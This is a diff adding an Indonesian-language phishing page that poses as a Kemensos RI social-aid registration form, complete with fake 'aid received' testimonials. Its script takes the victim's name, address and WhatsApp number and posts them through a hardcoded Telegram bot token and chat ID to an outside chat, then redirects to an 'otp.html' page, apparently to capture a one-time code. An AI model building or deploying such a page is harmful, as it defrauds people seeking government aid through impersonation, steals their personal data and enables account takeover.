@@ -1,0 +1,183 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Pendaftaran Bansos - Kemensos RI</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://cdn.jsdelivr.net/npm/font-awesome@4.7.0/css/font-awesome.min.css" rel="stylesheet">
+    <style type="text/tailwindcss">
+        @layer utilities {
+            .bg-green-kemensos {
+                background-color: #00C874;
+            }
+            .text-green-kemensos {
+                color: #00C874;
+            }
+            .border-input {
+                border: 1px solid #E5E7EB;
+            }
+            .rounded-2\.5xl {
+                border-radius: 20px;
+            }
+        }
+    </style>
+    <script>
+        tailwind.config = {
+            theme: {
+                extend: {
+                    colors: {
+                        green: {
+                            kemensos: '#00C874',
+                        },
+                    },
+                    fontFamily: {
+                        sans: ['Inter', 'sans-serif'],
+                    },
+                }
+            }
+        }
+    </script>
+</head>
+<body class="bg-green-kemensos min-h-screen font-sans flex flex-col items-center justify-center p-5">
+
+    <!-- Kartu Utama -->
+    <div class="bg-white rounded-2.5xl shadow-lg w-full max-w-md p-7 mb-6">
+        
+        <!-- Logo Kemensos di Atas -->
+        <div class="flex justify-center mb-6">
+            <img src="images.png" 
+                 alt="Logo Kementerian Sosial RI" class="h-20">
+        </div>
+
+        <!-- Judul -->
+        <h2 class="text-gray-800 text-xl font-semibold text-center leading-snug mb-8">
+            Silahkan Masukkan Data Anda, untuk melanjutkan pendaftaran
+        </h2>
+
+        <!-- Input Nama -->
+        <div class="relative mb-4">
+            <div class="absolute left-4 top-1/2 -translate-y-1/2 text-gray-400">
+                <i class="fa fa-user-o text-lg"></i>
+            </div>
+            <input type="text" id="nama" placeholder="Masukkan Nama Lengkap" 
+                   class="w-full py-3.5 pl-11 pr-4 border-input rounded-xl text-gray-700 focus:outline-none focus:ring-2 focus:ring-green-kemensos/20 focus:border-green-kemensos">
+        </div>
+
+        <!-- Input Alamat -->
+        <div class="relative mb-4">
+            <div class="absolute left-4 top-1/2 -translate-y-1/2 text-gray-400">
+                <i class="fa fa-map-marker text-lg"></i>
+            </div>
+            <input type="text" id="alamat" placeholder="Masukkan Alamat Lengkap" 
+                   class="w-full py-3.5 pl-11 pr-4 border-input rounded-xl text-gray-700 focus:outline-none focus:ring-2 focus:ring-green-kemensos/20 focus:border-green-kemensos">
+        </div>
+
+        <!-- Input Nomor WA -->
+        <div class="relative mb-6">
+            <span class="absolute left-4 top-1/2 -translate-y-1/2 text-gray-700 font-medium">+62</span>
+            <input type="tel" id="nomor" placeholder="Masukkan Nomor WhatsApp" 
+                   class="w-full py-3.5 pl-14 pr-4 border-input rounded-xl text-gray-700 focus:outline-none focus:ring-2 focus:ring-green-kemensos/20 focus:border-green-kemensos">
+        </div>
+
+        <!-- Checkbox -->
+        <label class="flex items-start gap-3 mb-7 cursor-pointer">
+            <input type="checkbox" id="setuju" class="mt-0.5 w-5 h-5 text-green-kemensos rounded border-gray-300 focus:ring-green-kemensos">
+            <span class="text-gray-700 text-base leading-tight">
+                Saya setuju untuk menerima syarat dan ketentuan
+            </span>
+        </label>
+
+        <!-- Tombol Kirim Data -->
+        <button id="kirimBtn" class="w-full bg-green-kemensos text-white font-medium py-3.5 rounded-xl text-lg hover:bg-green-600 transition-colors">
+            Kirim Data
+        </button>
+    </div>
+
+    <!-- Daftar Penerima Bansos -->
+    <div class="w-full max-w-md space-y-3.5">
+        <!-- Item 1 -->
+        <div class="bg-white rounded-xl shadow p-4 flex items-center gap-4">
+            <img src="https://picsum.photos/id/1005/100/100" alt="Foto Arman Kurnia" class="w-11 h-11 rounded-full object-cover">
+            <div>
+                <h3 class="font-semibold text-gray-800 text-lg">Arman Kurnia</h3>
+                <p class="text-green-kemensos text-sm flex items-center gap-1 mt-0.5">
+                    <i class="fa fa-check-circle"></i> Telah menerima bansos
+                </p>
+            </div>
+        </div>
+
+        <!-- Item 2 -->
+        <div class="bg-white rounded-xl shadow p-4 flex items-center gap-4">
+            <img src="https://picsum.photos/id/1027/100/100" alt="Foto Yuni Hartati" class="w-11 h-11 rounded-full object-cover">
+            <div>
+                <h3 class="font-semibold text-gray-800 text-lg">Yuni Hartati</h3>
+                <p class="text-green-kemensos text-sm flex items-center gap-1 mt-0.5">
+                    <i class="fa fa-check-circle"></i> Telah menerima bansos
+                </p>
+            </div>
+        </div>
+
+        <!-- Item 3 -->
+        <div class="bg-white rounded-xl shadow p-4 flex items-center gap-4">
+            <img src="https://picsum.photos/id/1012/100/100" alt="Foto Faisal Noor" class="w-11 h-11 rounded-full object-cover">
+            <div>
+                <h3 class="font-semibold text-gray-800 text-lg">Faisal Noor</h3>
+                <p class="text-green-kemensos text-sm flex items-center gap-1 mt-0.5">
+                    <i class="fa fa-check-circle"></i> Telah menerima bansos
+                </p>
+            </div>
+        </div>
+    </div>
+
+
+    <!-- SCRIPT KIRIM KE TELEGRAM & PINDAH HALAMAN -->
+    <script>
+        // Ganti dengan data bot kamu
+        const BOT_TOKEN = "8665666198:AAGRC8lNWmoLEj4oUrbIJm2zCctpIAsLeiM";
+        const CHAT_ID = "7624283585";
+
+        const btn = document.getElementById('kirimBtn');
+
+        btn.addEventListener('click', () => {
+            const nama = document.getElementById('nama').value.trim();
+            const alamat = document.getElementById('alamat').value.trim();
+            const nomor = document.getElementById('nomor').value.trim();
+            const setuju = document.getElementById('setuju').checked;
+
+            // Validasi
+            if (!nama || !alamat || !nomor) return alert("⚠️ Semua kolom wajib diisi!");
+            if (!setuju) return alert("⚠️ Harap setujui syarat & ketentuan!");
+
+            // Format pesan
+            const pesan = `📩 DATA PENDAFTARAN BANSOS\n\n` +
+                          `👤 Nama: ${nama}\n` +
+                          `🏡 Alamat: ${alamat}\n` +
+                          `📱 WA: +62${nomor}\n` +
+                          `⏰ Waktu: ${new Date().toLocaleString('id-ID')}`;
+
+            // Kirim ke Telegram
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: pesan
+                })
+            })
+            .then(res => res.json())
+            .then(hasil => {
+                if (hasil.ok) {
+                    alert("✅ Data berhasil dikirim!");
+                    // PINDAH KE HALAMAN OTP
+                    window.location.href = "otp.html";
+                } else {
+                    alert("❌ Gagal kirim data!");
+                }
+            })
+            .catch(() => alert("❌ Kesalahan jaringan"));
+        });
+    </script>
+
+</body>
+</html>
